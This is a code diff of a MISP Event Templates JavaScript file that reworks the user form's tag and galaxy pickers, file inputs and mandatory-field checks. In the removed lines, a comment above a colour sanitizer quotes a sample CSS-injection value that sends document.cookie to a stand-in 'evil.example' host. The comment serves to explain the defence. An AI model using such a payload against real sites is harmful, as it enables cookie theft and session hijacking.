@@ -1,311 +1,472 @@
 /*
- * MISP Event Templates — Overmind user-form Tom Select pickers
- * (Phase 3.4.2).
+ * MISP Event Templates — the Overmind user form's controls, layered on
+ * event-templates/user_form.js, which collects, checks and posts the answers
+ * from the .et-value[data-et-path] inputs:
  *
- * Additive enhancement layered on top of event-templates/user_form.js.
- * Keeps user_form.js unchanged: writes the user's tag / galaxy
- * selections into the same hidden .et-value[data-et-csv="1"] inputs
- * the submit flow already reads on POST to /instantiate.
+ *   - a tag or galaxy field opens the column browser of the filter bars and
+ *     the event's tag and galaxy pickers (index-filter-browser.js), held to
+ *     the field's taxonomies or galaxy types; the browser is one per page, so
+ *     it moves to the field opened, and each pick is one hidden .et-value;
+ *   - a list of values (an object template's values_list or sane_default, a
+ *     boolean) becomes a TomSelect in its shared box;
+ *   - an object's file relation reads its file(s) onto its hidden .et-value;
+ *   - an answer added to a repeatable field is dressed the same way;
+ *   - a mandatory field shows it is missing once the reporter has been
+ *     through it, and the footer counts what is left.
  *
- *   - Tag picker  : preloads /tags/index.json once on first focus,
- *                   filters client-side by data-et-restrict-taxonomies.
- *   - Galaxy picker: async-loads /galaxy_clusters/search?galaxy_type=…
- *                   on each keystroke (debounced by Tom Select).
- *                   Multi-galaxy fields with several types fan out to
- *                   one search request per type and merge results.
+ * Listeners hang on the form's root, which each modal load replaces, so a
+ * second opening does not double them.
  */
 (function () {
     'use strict';
 
-    if (typeof window.TomSelect === 'undefined') { return; }
-
     const cfg = window.ET_USER_FORM_CONFIG || {};
-    const BASE = cfg.baseurl || '';
+    const T = cfg.texts || {};
+    const root = document.querySelector('.event-template-user-form');
+    if (!root || root.dataset.etDressed) { return; }
+    root.dataset.etDressed = '1';
 
-    // ---------- shared bits ----------
+    const form = root.querySelector('#et-user-form');
 
-    function csvSync($valueInput, values) {
-        $valueInput.value = (values || []).join(', ');
-        $valueInput.dispatchEvent(new Event('input', {bubbles: true}));
-    }
-    function readInitialCsv($valueInput) {
-        return ($valueInput.value || '')
-            .split(',')
-            .map((s) => s.trim())
-            .filter(Boolean);
-    }
-    function parseRestrictAttr($field, attr) {
-        const raw = $field.getAttribute(attr) || '[]';
-        try {
-            const v = JSON.parse(raw);
-            return Array.isArray(v) ? v : [];
-        } catch (e) {
-            return [];
-        }
-    }
-    // Tag.colour comes from the DB (settable by anyone with tag-edit
-    // permission). Restrict to hex literals + a small set of named
-    // colour keywords so a hostile colour like
-    //   "red; background-image:url(http://evil.example/exfil?c="+document.cookie+")"
-    // can't smuggle declarations into the swatch's style attribute.
-    function safeColour(input) {
-        const fallback = '#777';
-        if (typeof input !== 'string') { return fallback; }
-        const s = input.trim();
-        if (/^#(?:[0-9a-fA-F]{3,4}|[0-9a-fA-F]{6}|[0-9a-fA-F]{8})$/.test(s)) {
-            return s;
-        }
-        if (/^[a-zA-Z]{3,32}$/.test(s)) {
-            return s;
-        }
-        return fallback;
+    // ---------- tags and galaxy clusters ----------
+
+    let open = null;
+
+    function onlyOf(field) {
+        return (field.getAttribute('data-et-only') || '').split(',')
+            .map((s) => s.trim()).filter(Boolean);
     }
 
-    // ---------- tag picker ----------
+    function withOnly(url, only) {
+        if (!url || !only.length) { return url; }
+        return url + (url.indexOf('?') === -1 ? '?' : '&') + 'only=' + encodeURIComponent(only.join(','));
+    }
 
-    let tagCachePromise = null;
-    function loadTagCache() {
-        if (tagCachePromise) { return tagCachePromise; }
-        tagCachePromise = fetch(BASE + '/tags/index.json', {
-            credentials: 'same-origin',
-            headers: {
-                'Accept': 'application/json',
-                'X-Requested-With': 'XMLHttpRequest'
-            }
-        }).then((r) => {
-            if (!r.ok) { throw new Error('HTTP ' + r.status); }
-            return r.json();
-        }).then((payload) => {
-            const rows = Array.isArray(payload)
-                ? payload
-                : (payload && Array.isArray(payload.Tag) ? payload.Tag : []);
-            return rows.map((row) => {
-                const t = row.Tag || row;
-                return {
-                    name: (t.name || '').toString(),
-                    colour: (t.colour || '').toString()
-                };
-            }).filter((t) => t.name !== '');
+    function picks(field) {
+        if (!field._etPicks) { field._etPicks = []; }
+        return field._etPicks;
+    }
+
+    function isTlp(name) { return /^tlp:/i.test(name || ''); }
+
+    function writeValues(field) {
+        const box = field.querySelector('[data-et-label-values]');
+        const path = field.getAttribute('data-et-element-id');
+        box.innerHTML = '';
+        picks(field).forEach((p) => {
+            const input = document.createElement('input');
+            input.type = 'hidden';
+            input.className = 'et-value';
+            input.setAttribute('data-et-path', path);
+            input.value = p.value;
+            box.appendChild(input);
         });
-        return tagCachePromise;
-    }
-    function tagMatchesRestrict(name, restrict) {
-        if (!restrict.length) { return true; }
-        return restrict.some((tax) => name.indexOf(tax + ':') === 0);
+        // user_form.js rechecks the mandatory fields on input.
+        box.dispatchEvent(new Event('input', {bubbles: true}));
     }
 
-    // A TLP tag states one sensitivity level: picking a second one replaces the
-    // first rather than stacking a contradiction.
-    function isTlp(name) {
-        return /^tlp:/i.test(name || '');
+    function removeButton(onRemove) {
+        const b = document.createElement('button');
+        b.type = 'button';
+        b.className = 'hg-act';
+        b.title = T.remove || 'Remove';
+        b.setAttribute('aria-label', T.remove || 'Remove');
+        b.innerHTML = '&times;';
+        b.addEventListener('click', (e) => {
+            e.preventDefault();
+            e.stopPropagation();
+            onRemove();
+        });
+        return b;
     }
 
-    function attachTagPicker($field) {
-        const $select = $field.querySelector('.et-tag-select');
-        const $value = $field.querySelector('.et-value');
-        const $selected = $field.querySelector('.et-tag-selected');
-        const $empty = $field.querySelector('.et-tag-selected-empty');
-        if (!$select || !$value) { return; }
-        const multiple = $field.getAttribute('data-et-multiple') === '1';
-        const restrict = parseRestrictAttr(
-            $field, 'data-et-restrict-taxonomies'
-        );
-
-        // name -> colour, filled in as the cache arrives.
-        const colours = {};
-        let selected = readInitialCsv($value);
-
-        function render() {
-            if ($empty) { $empty.classList.toggle('d-none', selected.length > 0); }
-            if (!$selected) { return; }
-            $selected.innerHTML = window.TagChips.collection(selected.map(function (name) {
-                return { name: name, colour: colours[name] };
-            }), { searchUrl: '' });
-            $selected.querySelectorAll('.hg-unit').forEach(function (unit) {
-                const key = unit.getAttribute('data-tag-name');
-                const name = selected.find(function (n) { return n.toLowerCase() === key; });
-                if (name === undefined) { return; }
-                const remove = document.createElement('button');
-                remove.type = 'button';
-                remove.className = 'hg-act';
-                remove.setAttribute('aria-label', 'Remove');
-                remove.title = 'Remove';
-                remove.innerHTML = '&times;';
-                remove.addEventListener('click', function () {
-                    selected = selected.filter(function (n) { return n !== name; });
-                    render();
-                    csvSync($value, selected);
-                });
-                unit.appendChild(remove);
+    function drawChips(field) {
+        const kind = field.getAttribute('data-et-kind');
+        const el = field.querySelector('[data-et-label-chips]');
+        const list = picks(field);
+        if (!window.TagChips) {
+            el.textContent = list.map((p) => p.label || p.value).join(', ');
+            return;
+        }
+        if (kind === 'tag') {
+            el.innerHTML = list.length ? window.TagChips.collection(list.map((p) => ({
+                name: p.value, colour: p.colour || '#0088cc'
+            })), {searchUrl: ''}) : '';
+            el.querySelectorAll('.hg-unit[data-tag-name]').forEach((unit) => {
+                const p = list.find((x) => x.value.toLowerCase() === unit.getAttribute('data-tag-name'));
+                if (p) { unit.appendChild(removeButton(() => unpick(field, p.value))); }
+            });
+        } else {
+            el.innerHTML = list.length ? window.TagChips.clusters(list.map((p) => ({
+                value: p.label, galaxy: p.galaxy, iconClass: p.icon
+            })), {href: () => null}) : '';
+            el.querySelectorAll('.hg-unit[data-cluster-name]').forEach((unit) => {
+                const value = unit.getAttribute('data-cluster-name');
+                const galaxy = unit.getAttribute('data-galaxy-name');
+                const p = list.find((x) => String(x.label).toLowerCase() === value
+                    && String(x.galaxy || '').toLowerCase() === galaxy);
+                if (p) { unit.appendChild(removeButton(() => unpick(field, p.value))); }
             });
         }
+    }
 
-        function addTag(name) {
-            if (!name) { return; }
-            if (!multiple) {
-                selected = [name];
-            } else {
-                // One TLP level at a time; everything else just dedupes.
-                if (isTlp(name)) {
-                    selected = selected.filter(function (n) { return !isTlp(n); });
+    function toPick(kind, row) {
+        const style = row.style || {};
+        if (kind === 'tag') { return {value: row.value, colour: style.colour || null}; }
+        const m = /^misp-galaxy:([^=]+)=/.exec(String(row.value || ''));
+        return {
+            value: row.value,
+            label: row.label || row.value,
+            galaxy: style.galaxy || (m ? m[1] : ''),
+            icon: style.icon || null
+        };
+    }
+
+    function setPicks(field, list) {
+        field._etPicks = list;
+        drawChips(field);
+        writeValues(field);
+        if (open && open.field === field && open.handle) {
+            open.handle.select(list.map((p) => ({value: p.value})));
+        }
+    }
+
+    function unpick(field, value) {
+        setPicks(field, picks(field).filter((p) => p.value !== value));
+        touch(field);
+    }
+
+    // A row of the browser ticked or unticked; a tag collection brings its tags.
+    function toggle(field, row, on) {
+        const kind = field.getAttribute('data-et-kind');
+        const multiple = field.getAttribute('data-et-multiple') === '1';
+        let list = picks(field).slice();
+        const incoming = row.collection
+            ? row.collection.tags.map((t) => ({value: t.name, colour: t.colour || null}))
+            : [toPick(kind, row)];
+        incoming.forEach((p) => {
+            const i = list.findIndex((x) => x.value === p.value);
+            if (on) {
+                if (!multiple) {
+                    list = [];
+                } else if (kind === 'tag' && isTlp(p.value)) {
+                    // One TLP level at a time.
+                    list = list.filter((x) => !isTlp(x.value));
                 }
-                if (selected.indexOf(name) === -1) { selected.push(name); }
-            }
-            render();
-            csvSync($value, selected);
-        }
-
-        function renderOption(data) {
-            return '<div class="py-1">'
-                + window.TagChips.chip({ name: data.name, colour: data.colour }, { searchUrl: '' })
-                + '</div>';
-        }
-
-        const ts = new window.TomSelect($select, {
-            valueField: 'name',
-            labelField: 'name',
-            searchField: ['name'],
-            // The box only ever holds the term being picked — the selection
-            // itself is the badge list below.
-            maxItems: 1,
-            maxOptions: 200,
-            create: false,
-            preload: 'focus',
-            // The list is cached client-side, so an empty query is cheap and
-            // useful: clearing the box shows the whole (restricted) list again,
-            // where Tom Select's default only loads for a non-empty term.
-            shouldLoad: () => true,
-            render: {option: renderOption, item: renderOption},
-            load(query, callback) {
-                loadTagCache().then((rows) => {
-                    const term = (query || '').toLowerCase();
-                    const filtered = rows
-                        .filter((r) => tagMatchesRestrict(r.name, restrict))
-                        .filter((r) => !term ||
-                            r.name.toLowerCase().indexOf(term) !== -1);
-                    filtered.forEach((r) => { colours[r.name] = r.colour; });
-                    // Colours for values restored from the CSV arrive with the
-                    // cache, so repaint what is already selected.
-                    render();
-                    callback(filtered.slice(0, 200));
-                }).catch(() => callback());
-            },
-            onItemAdd(value) {
-                addTag(value);
-                // Free the box for the next search, like the picker modal does.
-                window.setTimeout(() => { ts.clear(true); ts.blur(); }, 0);
+                if (!list.some((x) => x.value === p.value)) { list.push(p); }
+            } else if (i !== -1) {
+                list.splice(i, 1);
             }
         });
-
-        render();
-        return ts;
-    }
-
-    // ---------- galaxy cluster picker ----------
-
-    function attachGalaxyPicker($field) {
-        const $select = $field.querySelector('.et-galaxy-select');
-        const $value = $field.querySelector('.et-value');
-        if (!$select || !$value) { return; }
-        const multiple = $field.getAttribute('data-et-multiple') === '1';
-        const types = parseRestrictAttr(
-            $field, 'data-et-restrict-galaxy-types'
-        );
-        const initial = readInitialCsv($value);
-
-        // Values restored from the CSV are bare tag names with no galaxy.
-        function clusterChip(data) {
-            if (!data.galaxy) {
-                return window.TagChips.chip({ name: data.value }, { searchUrl: '' });
-            }
-            return window.TagChips.cluster({
-                value: data.label,
-                galaxy: data.galaxy,
-                galaxy_id: data.galaxy_id,
-                iconClass: data.icon_class
-            }, { href: () => null });
+        setPicks(field, list);
+        if (on && !multiple && open && open.field === field) {
+            // One answer: it is given, the browser can go.
+            window.setTimeout(() => {
+                if (open && open.field === field) {
+                    closeBrowser();
+                    field.querySelector('.et-label-box').focus();
+                }
+            }, 150);
         }
+    }
 
-        const ts = new window.TomSelect($select, {
-            valueField: 'value',
-            labelField: 'label',
-            searchField: ['label', 'value', 'description'],
-            options: initial.map((v) => ({value: v, label: v})),
-            items: initial,
-            maxItems: multiple ? null : 1,
-            maxOptions: 200,
-            create: false,
-            plugins: multiple ? ['remove_button'] : [],
-            placeholder: multiple
-                ? 'Search galaxy clusters…'
-                : 'Pick a galaxy cluster…',
-            load(query, callback) {
-                if (!types.length) {
-                    // Without a galaxy_type restriction the search
-                    // endpoint requires one; skip silently rather than
-                    // 400 on every keystroke. The PRD enforces a
-                    // restriction at the builder level.
-                    callback();
-                    return;
-                }
-                Promise.all(types.map((type) =>
-                    fetch(BASE + '/galaxy_clusters/search?galaxy_type=' +
-                          encodeURIComponent(type) +
-                          (query ? '&q=' + encodeURIComponent(query) : ''), {
-                        credentials: 'same-origin',
-                        headers: {
-                            'Accept': 'application/json',
-                            'X-Requested-With': 'XMLHttpRequest'
-                        }
-                    }).then((r) => r.ok ? r.json() : []).catch(() => [])
-                )).then((results) => {
-                    const seen = {};
-                    const merged = [];
-                    results.forEach((rows) => {
-                        (rows || []).forEach((row) => {
-                            if (!row || !row.value) { return; }
-                            if (seen[row.value]) { return; }
-                            seen[row.value] = true;
-                            merged.push(row);
-                        });
-                    });
-                    callback(merged);
-                });
-            },
-            render: {
-                option(data, escape) {
-                    const desc = data.description
-                        ? ('<div style="color:var(--misp-ink-muted, #888);' +
-                           'font-size:11px;' +
-                           'max-height:3em;overflow:hidden;">' +
-                           escape(data.description) + '</div>')
-                        : '';
-                    return '<div class="py-1">' + clusterChip(data) + desc + '</div>';
-                },
-                item(data) {
-                    return '<div>' + clusterChip(data) + '</div>';
-                }
-            },
-            onChange(values) {
-                const arr = Array.isArray(values)
-                    ? values
-                    : (values ? [values] : []);
-                csvSync($value, arr);
-            }
+    function openBrowser(field) {
+        if (open && open.field === field) {
+            closeBrowser();
+            return;
+        }
+        closeBrowser();
+        const kind = field.getAttribute('data-et-kind');
+        const labels = cfg.labels || {};
+        const conf = labels[kind];
+        const host = field.querySelector('[data-et-label-host]');
+        const box = field.querySelector('.et-label-box');
+        if (!conf || !host || typeof window.loadIndexFilterBrowser !== 'function') { return; }
+        const only = onlyOf(field);
+        const state = {field: field, handle: null};
+        open = state;
+        host.hidden = false;
+        box.setAttribute('aria-expanded', 'true');
+        window.loadIndexFilterBrowser(cfg.browserAssets).then(() => {
+            if (open !== state || !host.isConnected) { return; }
+            host.innerHTML = '';
+            state.handle = window.IndexFilterBrowser.mount(host, {
+                kind: conf.kind,
+                scopes: withOnly(conf.scopes, only),
+                source: withOnly(conf.source, only),
+                tree: conf.tree,
+                label: conf.label,
+                strings: labels.strings || {},
+                selection: picks(field).map((p) => ({value: p.value})),
+                open: only.length === 1 ? only[0] : null,
+                onToggle: (row, on) => toggle(field, row, on),
+                reserve: 420
+            });
+            state.handle.focus();
+        }, () => {
+            host.textContent = T.browserFailed || 'The browser could not be loaded.';
         });
-        return ts;
     }
 
-    // ---------- bootstrap on DOMContentLoaded ----------
-
-    function attachAll() {
-        document.querySelectorAll('.et-tag-field').forEach(attachTagPicker);
-        document.querySelectorAll('.et-galaxy-field').forEach(attachGalaxyPicker);
+    function closeBrowser() {
+        if (!open) { return; }
+        const state = open;
+        open = null;
+        if (state.handle) { state.handle.destroy(); }
+        const host = state.field.querySelector('[data-et-label-host]');
+        host.hidden = true;
+        host.innerHTML = '';
+        state.field.querySelector('.et-label-box').setAttribute('aria-expanded', 'false');
+        touch(state.field);
     }
 
-    if (document.readyState === 'loading') {
-        document.addEventListener('DOMContentLoaded', attachAll);
-    } else {
-        attachAll();
+    root.addEventListener('click', (e) => {
+        const box = e.target.closest('.et-label-box');
+        if (box && !e.target.closest('.hg-act')) {
+            e.preventDefault();
+            openBrowser(box.closest('.et-label-field'));
+        }
+    });
+    root.addEventListener('keydown', (e) => {
+        const box = e.target.closest('.et-label-box');
+        if (box && (e.key === 'Enter' || e.key === ' ')) {
+            e.preventDefault();
+            openBrowser(box.closest('.et-label-field'));
+            return;
+        }
+        // The browser leaves Escape to its host: close it, not the modal.
+        if (e.key === 'Escape' && open && e.target.closest('[data-et-label-host]')) {
+            e.preventDefault();
+            e.stopPropagation();
+            const field = open.field;
+            closeBrowser();
+            field.querySelector('.et-label-box').focus();
+        }
+    });
+
+    // ---------- lists of values ----------
+
+    function dressSelects(scope) {
+        if (typeof window.TomSelect === 'undefined') { return; }
+        scope.querySelectorAll('select[data-et-choices]').forEach((el) => {
+            if (el.tomselect) { return; }
+            const suggest = el.getAttribute('data-et-choices') === 'suggest';
+            const empty = el.querySelector('option[value=""]');
+            new window.TomSelect(el, {
+                create: suggest,
+                createOnBlur: suggest,
+                persist: false,
+                allowEmptyOption: true,
+                maxOptions: 300,
+                placeholder: empty ? empty.textContent : '',
+                render: {
+                    item: (data, escape) => data.value === ''
+                        ? '<div class="text-body-secondary">' + escape(data.text) + '</div>'
+                        : '<div>' + escape(data.text) + '</div>',
+                    option_create: (data, escape) => '<div class="create">' + escape(data.input) + '</div>'
+                }
+            });
+        });
     }
+
+    // ---------- files of an object's attachment relations ----------
+
+    function humanSize(n) {
+        if (n < 1024) { return n + ' B'; }
+        if (n < 1024 * 1024) { return (n / 1024).toFixed(1) + ' KiB'; }
+        return (n / (1024 * 1024)).toFixed(1) + ' MiB';
+    }
+
+    function readFile(file) {
+        return new Promise((resolve, reject) => {
+            const reader = new FileReader();
+            reader.onload = () => resolve({
+                filename: file.name,
+                data: String(reader.result || '').split(',')[1] || ''
+            });
+            reader.onerror = () => reject(reader.error);
+            reader.readAsDataURL(file);
+        });
+    }
+
+    function fileRow(name, state, text) {
+        const row = document.createElement('div');
+        row.className = 'et-file-row' + (state ? ' is-' + state : '');
+        const n = document.createElement('span');
+        n.className = 'text-truncate';
+        n.textContent = name;
+        const s = document.createElement('span');
+        s.className = 'et-file-state';
+        s.textContent = text;
+        row.appendChild(n);
+        row.appendChild(s);
+        return row;
+    }
+
+    function showNames(wrap, files) {
+        const names = wrap.querySelector('[data-et-file-names]');
+        if (!names) { return; }
+        names.textContent = files.length ? files.map((f) => f.name).join(', ') : names.getAttribute('data-empty');
+        names.classList.toggle('is-set', files.length > 0);
+    }
+
+    root.addEventListener('change', (e) => {
+        const input = e.target;
+        if (!input.matches || !input.matches('.et-file input[type="file"]')) { return; }
+        const wrap = input.closest('.et-file');
+        const files = Array.prototype.slice.call(input.files || []);
+        showNames(wrap, files);
+        if (!input.classList.contains('et-rel-file')) { return; }
+        const hidden = wrap.querySelector('.et-value');
+        const list = wrap.querySelector('[data-et-rel-file-list]');
+        hidden._etFiles = [];
+        hidden.value = '';
+        list.innerHTML = '';
+        files.forEach((f) => list.appendChild(fileRow(f.name, '', (T.reading || 'Reading…') + ' ' + humanSize(f.size))));
+        hidden.dispatchEvent(new Event('input', {bubbles: true}));
+        Promise.all(files.map(readFile)).then((read) => {
+            if (input.files.length !== files.length) { return; }
+            hidden._etFiles = read;
+            hidden.value = read.map((f) => f.filename).join(', ');
+            list.innerHTML = '';
+            files.forEach((f) => list.appendChild(fileRow(f.name, 'done', '✓ ' + humanSize(f.size))));
+            hidden.dispatchEvent(new Event('input', {bubbles: true}));
+        }, () => {
+            list.innerHTML = '';
+            files.forEach((f) => list.appendChild(fileRow(f.name, 'error', T.readFailed || 'The file could not be read.')));
+        });
+    });
+
+    // ---------- repeatable answers ----------
+
+    function numberEntries(field) {
+        const marks = field.querySelectorAll('.et-entries > .et-entry [data-et-entry-n]');
+        marks.forEach((mark, i) => { mark.textContent = marks.length > 1 ? '#' + (i + 1) : ''; });
+    }
+
+    root.addEventListener('et:entry-added', (e) => {
+        const entry = e.target;
+        if (typeof window.initDateFields === 'function') { window.initDateFields(entry); }
+        dressSelects(entry);
+        numberEntries(entry.closest('.et-field'));
+        const first = entry.querySelector('input:not([type="hidden"]):not(.d-none), textarea, select');
+        if (first && !first.classList.contains('visually-hidden')) { first.focus(); }
+        refresh();
+    });
+    root.addEventListener('et:entry-removed', (e) => {
+        numberEntries(e.target);
+        refresh();
+    });
+    // The last answer is emptied rather than removed: empty its dressed controls too.
+    root.addEventListener('et:entry-cleared', (e) => {
+        const entry = e.target;
+        entry.querySelectorAll('select[data-et-choices]').forEach((el) => {
+            if (el.tomselect) { el.tomselect.clear(true); }
+        });
+        entry.querySelectorAll('[data-date-field]').forEach((wrap) => {
+            const display = wrap.querySelector('[data-date-display]');
+            if (display) { display.value = ''; }
+        });
+        entry.querySelectorAll('.et-file').forEach((wrap) => {
+            const file = wrap.querySelector('input[type="file"]');
+            if (file) { file.value = ''; }
+            const hidden = wrap.querySelector('.et-value');
+            if (hidden) { hidden._etFiles = []; hidden.value = ''; }
+            const list = wrap.querySelector('[data-et-rel-file-list]');
+            if (list) { list.innerHTML = ''; }
+            showNames(wrap, []);
+        });
+        refresh();
+    });
+
+    // ---------- what is still missing ----------
+
+    function isFilled(field) {
+        if (field.getAttribute('data-et-element-type') === 'file_field') {
+            return !field.classList.contains('et-missing');
+        }
+        return Array.prototype.some.call(field.querySelectorAll('.et-value[data-et-path]'),
+            (input) => (input.value || '').trim() !== '');
+    }
+
+    function touch(field) {
+        if (field) { field.classList.add('et-touched'); }
+        refresh();
+    }
+
+    function showMissing(field, missing) {
+        field.classList.toggle('et-missing-shown', missing);
+        // An object is missing as a whole: its frame says so, not each of its attributes.
+        if (field.getAttribute('data-et-element-type') === 'object_field') { return; }
+        const boxes = field.querySelectorAll('.et-entries > .et-entry:first-child .ov-form-field, .et-label-box, .et-file-box');
+        boxes.forEach((box) => box.classList.toggle('is-invalid-field', missing));
+        field.querySelectorAll('.et-entries > .et-entry:first-child .ov-date-box').forEach((box) => {
+            box.classList.toggle('is-invalid', missing);
+        });
+        let msg = field.querySelector(':scope > .et-field-error');
+        if (missing) {
+            if (!msg) {
+                msg = document.createElement('div');
+                msg.className = 'ov-field-error et-field-error';
+                msg.innerHTML = '<i class="fas fa-circle-exclamation"></i><span></span>';
+                msg.querySelector('span').textContent = T.required || 'This field is required.';
+                field.appendChild(msg);
+            }
+        } else if (msg) {
+            msg.remove();
+        }
+    }
+
+    function refresh() {
+        let left = 0;
+        root.querySelectorAll('#et-user-form .et-field[data-et-mandatory="1"]').forEach((field) => {
+            const missing = !isFilled(field);
+            if (missing) { left++; }
+            showMissing(field, missing && field.classList.contains('et-touched'));
+        });
+        // A step with mandatory fields, all of them answered, gets its tick.
+        root.querySelectorAll('.et-step-item').forEach((step) => {
+            const fields = step.querySelectorAll('.et-field[data-et-mandatory="1"]');
+            const done = fields.length > 0 && Array.prototype.every.call(fields, isFilled);
+            step.classList.toggle('et-step-done', done);
+        });
+        const status = root.querySelector('#et-user-form-status');
+        if (status && !cfg.isPreview) {
+            status.className = 'ms-2 ' + (left ? 'text-body-secondary' : 'text-success');
+            status.textContent = left
+                ? '· ' + (T.missingCount || '%s mandatory field(s) left').replace('%s', left)
+                : '· ' + (T.ready || 'Every mandatory field is filled');
+        }
+    }
+
+    if (form) {
+        form.addEventListener('input', () => window.requestAnimationFrame(refresh));
+        form.addEventListener('change', () => window.requestAnimationFrame(refresh));
+        // A field is gone through once the focus leaves it after a change.
+        form.addEventListener('focusout', (e) => {
+            const field = e.target.closest && e.target.closest('.et-field');
+            if (!field || field.contains(e.relatedTarget)) { return; }
+            if (field.classList.contains('et-label-field') && open && open.field === field) { return; }
+            touch(field);
+        });
+    }
+
+    // Leaving a step shows what it still misses; the browser goes with it.
+    const accordion = root.querySelector('#etStepAccordion');
+    if (accordion) {
+        accordion.addEventListener('hide.bs.collapse', (e) => {
+            if (open && e.target.contains(open.field)) { closeBrowser(); }
+            e.target.querySelectorAll('.et-field').forEach((field) => field.classList.add('et-touched'));
+            refresh();
+        });
+    }
+
+    const modal = root.closest('.modal');
+    if (modal) { modal.addEventListener('hidden.bs.modal', closeBrowser, {once: true}); }
+
+    // ---------- start ----------
+
+    dressSelects(root);
+    root.querySelectorAll('.et-field[data-et-repeatable="1"]').forEach(numberEntries);
+    refresh();
 })();
